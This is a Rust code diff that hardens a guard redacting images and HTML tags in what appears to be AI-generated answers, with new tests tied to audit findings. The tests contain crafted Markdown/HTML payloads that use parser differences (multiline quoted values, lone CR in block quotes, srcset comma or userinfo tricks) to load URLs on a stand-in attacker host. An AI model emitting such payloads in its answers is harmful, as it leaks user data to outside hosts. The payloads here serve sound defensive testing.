@@ -27,7 +27,8 @@
 //! as `&#58;`, with any number of leading zeros, and Markdown escapes
 //! decoded; a reference CommonMark and HTML read differently makes the
 //! target unreadable); an image or tag that cannot be read whole is
-//! withheld, and what is left is checked again until nothing is found. A
+//! withheld (also a tag with a quoted value across lines: a renderer may
+//! end the HTML block inside it and go on in Markdown), and what is left is checked again until nothing is found. A
 //! tag the answer ends in without its `>` is judged as if closed at the end
 //! (a renderer closes it with its own markup) and withheld to the end if it
 //! loads something or a quote in it is still open. In streams, an image, tag or link still open is
@@ -256,7 +257,12 @@ impl Leaks {
                 let Ok(url) = base.join(target) else {
                     return false;
                 };
-                if !matches!(url.scheme(), "http" | "https") {
+                // A user name or password: `host,@other` or `host\u{a0}@other`
+                // is read with another host than a looser split shows.
+                if !matches!(url.scheme(), "http" | "https")
+                    || !url.username().is_empty()
+                    || url.password().is_some()
+                {
                     return false;
                 }
                 match url.host_str() {
@@ -330,16 +336,53 @@ impl Leaks {
         while let Some(off) = text[i..].find('<') {
             let start = i + off;
             i = start + 1;
+            // `</div …>`, `<!-- … -->`, `<? … ?>` load nothing on their
+            // own, but after a tag whose `>` a renderer dropped (a
+            // reference definition) the browser reads them as its rest:
+            // their attributes are judged like a tag's.
+            // A value across lines or a block quote may shift their
+            // quotes as for a start tag.
+            if markup::markup_start(text, start) {
+                let any_host = self.image_hosts.iter().any(|h| h == "*");
+                match markup::tag(text, start, &mut budget) {
+                    markup::Parse::Done(tag) => {
+                        if !self.tag_allowed(&tag)
+                            || (!any_host
+                                && (tag.multiline_value
+                                    || markup::quote_marker_inside(text, start..tag.end)))
+                        {
+                            found.push(start..tag.end);
+                        }
+                    }
+                    markup::Parse::Open => {
+                        let closed = format!("{}>", &text[start..]);
+                        let allowed = matches!(
+                            markup::tag(&closed, 0, &mut budget),
+                            markup::Parse::Done(tag) if self.tag_allowed(&tag)
+                                && (any_host
+                                    || !(tag.multiline_value
+                                        || markup::quote_marker_inside(text, start..text.len())))
+                        );
+                        if !allowed {
+                            found.push(start..text.len());
+                        }
+                    }
+                    markup::Parse::Unread => found.push(start..start + 2),
+                }
+                continue;
+            }
             if !markup::tag_start(text, start) {
                 continue;
             }
             match markup::tag(text, start, &mut budget) {
                 markup::Parse::Done(tag) => {
                     // In a block quote a renderer takes the `>` at the
-                    // start of a line away: the tag may read otherwise.
+                    // start of a line away, and a value across lines may
+                    // end in Markdown: the tag may read otherwise.
                     if !self.tag_allowed(&tag)
                         || (!self.image_hosts.iter().any(|h| h == "*")
-                            && markup::quote_marker_inside(text, start..tag.end))
+                            && (tag.multiline_value
+                                || markup::quote_marker_inside(text, start..tag.end)))
                     {
                         found.push(start..tag.end);
                     }
@@ -355,7 +398,8 @@ impl Leaks {
                         markup::Parse::Done(tag) => {
                             self.tag_allowed(&tag)
                                 && (self.image_hosts.iter().any(|h| h == "*")
-                                    || !markup::quote_marker_inside(text, start..text.len()))
+                                    || !(tag.multiline_value
+                                        || markup::quote_marker_inside(text, start..text.len())))
                         }
                         markup::Parse::Open | markup::Parse::Unread => false,
                     };
@@ -412,10 +456,9 @@ impl Leaks {
                 source = true;
                 markup::readings(value, false).is_some_and(|all| {
                     all.iter().all(|set| {
-                        set.split(',').all(|candidate| {
-                            let url = candidate.split_whitespace().next().unwrap_or("");
-                            url.is_empty() || self.image_allowed(url)
-                        })
+                        markup::srcset_urls(set)
+                            .into_iter()
+                            .all(|url| url.is_empty() || self.image_allowed(url))
                     })
                 })
             } else if name == "style" {
@@ -1332,6 +1375,132 @@ mod tests {
             "<div>\n\nok",
         ] {
             assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
+    }
+
+    /// F-025: a quoted value across lines may end in Markdown (an HTML
+    /// block ends at a blank line, a list item or comment at its line),
+    /// which renders `"` as `&quot;` and `&quot;` as `"`: the browser may
+    /// read an attribute this reader saw inside the value.
+    #[test]
+    fn values_across_lines_are_withheld() {
+        let l = leaks();
+        for text in [
+            // (a) marked, commonmark.js, markdown-it.
+            "<table title=\"\n\nx\"\n\n<div class=\" background=https://attacker.example/MARKER z=\"w\">",
+            // (b) pulldown-cmark.
+            "<table title=\"\n\nx&quot; background=https://attacker.example/MARKER\n\n<div title=\"\">",
+            // Control.
+            "<table background=https://attacker.example/MARKER>",
+            // The block ends without a blank line.
+            "- <table title=\"\nx&quot; background=https://attacker.example/MARKER\">",
+            "<!-- --> <table title='\nx&#39; background=https://attacker.example/MARKER'>",
+            // Not closed before the end.
+            "<table title=\"\n\nx&quot; background=https://attacker.example/MARKER",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text} -> {out}");
+            assert!(!out.contains("<table"), "{text} -> {out}");
+        }
+        // Values on one line, and tags across lines outside values, stay.
+        for text in [
+            "<div title=\"a &quot; b\">x</div>",
+            "<div\n  class=\"note\">x</div>",
+        ] {
+            assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
+    }
+
+    /// A lone CR ends a line for every renderer: a `>` after it in a block
+    /// quote is taken away like after LF, and the tag may go on.
+    #[test]
+    fn block_quote_markers_after_a_lone_cr_are_seen() {
+        let l = Leaks::new(AnswerGuard::Redact, vec![]);
+        for text in [
+            "> <table title=\"x\"\r> background=https://attacker.example/MARKER>",
+            "> x <table title=\"x\"\r> background=https://attacker.example/MARKER>",
+            "> <img src=/ok.png\r> srcset=\"https://attacker.example/MARKER 1x\">",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            // The rest is text: no tag is left to carry it.
+            assert!(
+                !out.contains("<table") && !out.contains("<img"),
+                "{text:?} -> {out:?}"
+            );
+        }
+        // With LF and CRLF it was already seen.
+        for eol in ["\n", "\r\n"] {
+            let text =
+                format!("> <table title=\"x\"{eol}> background=https://attacker.example/MARKER>");
+            assert_eq!(l.redact(&text, None).1, ["IMAGE"], "{text:?}");
+        }
+    }
+
+    /// A renderer drops a reference definition, and with it the `>` this
+    /// guard reads as a tag's end: the browser reads what comes next
+    /// (`</div …>`, `<!-- … -->`, `<? … ?>`) as the rest of the tag. Its
+    /// attributes are judged like a tag's.
+    #[test]
+    fn end_tags_comments_and_instructions_are_judged() {
+        let l = Leaks::new(AnswerGuard::Redact, vec![]);
+        for text in [
+            "<table x\n\n[d]: <u>\n\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: /u \">\"\n\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: <u>\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: <u>\n\n<!-- background=https://attacker.example/MARKER -->",
+            "<table x\n\n[d]: <u>\n\n<? background=https://attacker.example/MARKER ?>",
+            "- <table x\n\n  [d]: <u>\n\n  </div background=https://attacker.example/MARKER>",
+            // With a value across lines in the continuation (F-025).
+            "<table x\n\n[d]: <u>\n\n</div title=\"\n\nx\"\n\n<div class=\" background=https://attacker.example/MARKER z=\"w\">",
+            "<table x\n\n[d]: <u>\n\n</div title=\"\n\nx&quot; background=https://attacker.example/MARKER\n\n<div title=\"\">",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            assert!(!out.contains("attacker.example"), "{text:?} -> {out:?}");
+        }
+        // Plain end tags, comments and instructions stay.
+        for text in [
+            "<div>x</div>",
+            "<!-- a note -->",
+            "<?xml version=\"1.0\"?>",
+            "<details><summary>s</summary>x</details>",
+        ] {
+            assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
+    }
+
+    /// F-017, F-026: a `srcset` is split as the HTML spec does: a candidate
+    /// URL runs to ASCII whitespace (a comma in it, or Unicode whitespace,
+    /// does not end it), and is judged whole.
+    #[test]
+    fn srcset_candidates_are_read_whole() {
+        let l =
+            Leaks::new(AnswerGuard::Redact, vec![]).with_image_hosts(vec!["cdn.example".into()]);
+        for url in [
+            "https://cdn.example,@attacker.example/MARKER 1x",
+            "https://cdn.example,@attacker.example/MARKER",
+            "https://cdn.example\u{a0}@attacker.example/MARKER 1x",
+            "https://cdn.example\u{b}@attacker.example/MARKER 1x",
+            "https://cdn.example\u{2028}@attacker.example/MARKER 1x",
+            "https://cdn.example\u{3000}@attacker.example/MARKER 1x",
+            "/ok.png 1x, https://cdn.example,@attacker.example/MARKER 2x",
+            "/ok.png (a,b), https://attacker.example/MARKER 2x",
+        ] {
+            for attr in ["srcset", "imagesrcset"] {
+                let text = format!("<img src=/ok.png {attr}=\"{url}\">");
+                let (out, kinds) = l.redact(&text, None);
+                assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            }
+        }
+        for set in [
+            "https://cdn.example/a.png 1x, https://cdn.example/b.png 2x",
+            "/a.png 480w,/b.png 800w",
+            "https://cdn.example/a.png,, /b.png 2x",
+            "/a.png",
+        ] {
+            let text = format!("<img src=/ok.png srcset=\"{set}\">");
+            assert_eq!(l.redact(&text, None), (text.clone(), vec![]), "{text}");
         }
     }
 }
